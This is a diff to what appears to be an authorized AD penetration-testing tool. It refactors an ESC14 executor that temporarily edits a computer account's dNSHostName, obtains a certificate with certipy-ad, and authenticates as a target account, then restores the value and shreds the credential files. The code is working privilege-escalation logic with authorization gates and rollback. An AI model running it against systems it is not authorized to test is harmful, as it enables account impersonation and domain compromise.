@@ -68,6 +68,14 @@ def _subject_certificate_matches(path: Path, subject: str, issuer: str | None) -
 class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
     mapping_pattern = _SUBJECT_ONLY
     scenario = "D"
+    source_description = "computer DNS"
+    credential_error = "computer_credential_required"
+    source_unreadable_error = "computer_dns_unreadable"
+    source_already_error = "computer_dns_already_matches"
+    source_unconfirmed_error = "esc14_subject_dns_unconfirmed"
+    source_restore_error = "esc14_subject_dns_restore_unverified"
+    source_write_op = "esc14_subject_computer_dns_write"
+    source_step_suffix = "dns"
     verified_recipe = True  # owned-lab CLI proof: both variants, default and retained
     recipe_ref = (
         "existing subject target mapping -> temporary computer dNSHostName edit "
@@ -132,6 +140,18 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
         steps.append(StepRecord(label, ok, redact_argv(safe), res.returncode))
         return ok
 
+    def _identity_eligible(self, ctx, auth):
+        return auth is not None and auth[0].endswith("$")
+
+    def _read_source(self, ctx, auth, account, steps, label):
+        return self._read_dns(ctx, auth, account, steps, label)
+
+    def _set_source(self, ctx, auth, account, value, steps, label, *, expected=None):
+        return self._set_dns(ctx, auth, account, value, steps, label)
+
+    def _source_matches(self, current, mapped, baseline=None):
+        return isinstance(current, str) and current.casefold() == mapped.casefold()
+
     def teardown(self, ctx, obligation, steps=None):
         steps = [] if steps is None else steps
         auth = self._auth(ctx)
@@ -139,22 +159,23 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
         restored = False
         try:
             if auth is not None:
-                readable, current = self._read_dns(ctx, auth, obligation["victim"], steps,
-                                                    "read_esc14_subject_before_restore")
+                readable, current = self._read_source(ctx, auth, obligation["victim"], steps,
+                                                       "read_esc14_subject_before_restore")
                 baseline = obligation["baseline"]
                 if readable and current == baseline:
                     restored = True
-                elif readable and current == obligation["dns"]:
-                    wrote = self._set_dns(ctx, auth, obligation["victim"], baseline,
-                                          steps, "restore_esc14_subject_dns")
-                    readable, after = self._read_dns(ctx, auth, obligation["victim"], steps,
-                                                     "verify_esc14_subject_dns")
+                elif readable and self._source_matches(current, obligation["dns"], baseline):
+                    wrote = self._set_source(ctx, auth, obligation["victim"], baseline,
+                                             steps, f"restore_esc14_subject_{self.source_step_suffix}",
+                                             expected=current)
+                    readable, after = self._read_source(ctx, auth, obligation["victim"], steps,
+                                                        f"verify_esc14_subject_{self.source_step_suffix}")
                     restored = wrote and readable and after == baseline
         finally:
             _shred(folder)
         gone = not list(folder.glob("*.pfx")) and not list(folder.glob("*.ccache"))
         return {"performed": True, "verified": restored and gone,
-                "method": "restore exact prior computer DNS, read back, destroy PFX/cache"}
+                "method": f"restore exact prior {self.source_description}, read back, destroy PFX/cache"}
 
     def execute(self, ctx, finding, params):
         cfg, v = ctx.config, values(params)
@@ -171,8 +192,8 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
             return artifact
 
         auth = self._auth(ctx)
-        if auth is None or not auth[0].endswith("$"):
-            errors.append("computer_credential_required")
+        if not self._identity_eligible(ctx, auth):
+            errors.append(self.credential_error)
             return finish()
         if cfg.retain_access and ctx.composed:
             errors.append("retention_unsupported_in_composed_chain")
@@ -210,15 +231,18 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
         issuer, subject = candidates[0]
         dns = _SUBJECT.fullmatch(subject)[1]
         victim = auth[0]
-        readable, baseline = self._read_dns(ctx, auth, victim, steps,
-                                            "baseline_esc14_subject_dns")
+        if _account(target).casefold() == _account(victim).casefold():
+            errors.append("target_equals_source")
+            return finish()
+        readable, baseline = self._read_source(ctx, auth, victim, steps,
+                                               f"baseline_esc14_subject_{self.source_step_suffix}")
         if not readable:
-            errors.append("computer_dns_unreadable")
+            errors.append(self.source_unreadable_error)
             return finish()
-        if baseline is not None and baseline.casefold() == dns.casefold():
-            errors.append("computer_dns_already_matches")
+        if self._source_matches(baseline, dns, baseline):
+            errors.append(self.source_already_error)
             return finish()
-        op = "esc14_subject_computer_dns_write"
+        op = self.source_write_op
         verdict = ctx.authorizer.authorize(op, {"victim": victim, "target_account": target})
         if verdict == "denied":
             gate.update(classifier="denied", op=op)
@@ -237,19 +261,20 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
             edited = issued = authenticated = reauthed = False
             pfx_bytes = cache_bytes = None
             try:
-                before_ok, before = self._read_dns(ctx, auth, victim, steps,
-                                                   "recheck_esc14_subject_dns")
+                before_ok, before = self._read_source(ctx, auth, victim, steps,
+                                                      f"recheck_esc14_subject_{self.source_step_suffix}")
                 if not before_ok or before != baseline:
                     errors.append("esc14_subject_baseline_changed")
                 else:
-                    wrote = self._set_dns(ctx, auth, victim, dns, steps,
-                                          "set_esc14_subject_dns")
+                    wrote = self._set_source(ctx, auth, victim, dns, steps,
+                                             f"set_esc14_subject_{self.source_step_suffix}",
+                                             expected=before)
                     mutation["applied"] = wrote
-                    read_ok, current = self._read_dns(ctx, auth, victim, steps,
-                                                      "verify_esc14_subject_dns_set")
-                    edited = wrote and read_ok and current is not None and current.casefold() == dns.casefold()
+                    read_ok, current = self._read_source(ctx, auth, victim, steps,
+                                                         f"verify_esc14_subject_{self.source_step_suffix}_set")
+                    edited = wrote and read_ok and self._source_matches(current, dns, baseline)
                     if not edited:
-                        errors.append("esc14_subject_dns_unconfirmed")
+                        errors.append(self.source_unconfirmed_error)
                 if edited:
                     user, certipy_auth, _ = auth
                     req_argv = ["certipy-ad", "req", "-u", f"{user}@{cfg.domain}",
@@ -308,7 +333,7 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
                 if mutation["rollback"]["verified"]:
                     ctx._pending_teardown = None
                 else:
-                    errors.append("esc14_subject_dns_restore_unverified")
+                    errors.append(self.source_restore_error)
 
             complete = edited and issued and authenticated and reauthed and mutation["rollback"]["verified"]
             if complete and cfg.retain_access:
@@ -324,7 +349,7 @@ class _ADCSESC14SubjectExecutor(ADCSESC14EmailExecutor):
             artifact["complete"] = complete
             artifact["terminal_fact"] = proof.build_terminal_fact(
                 self.terminal_kind, ok=complete, impersonated=f"{_account(target)}@{cfg.domain}",
-                predicate=(f"used an existing ESC14-{self.scenario} target mapping, restored computer DNS, "
+                predicate=(f"used an existing ESC14-{self.scenario} target mapping, restored {self.source_description}, "
                            "and authenticated as target through a new certificate and ticket"
                            if complete else "ESC14 subject target authentication or rollback not proved"),
                 proof_token=proof.proof_token(self.technique, cfg.domain, target, v["ca"],
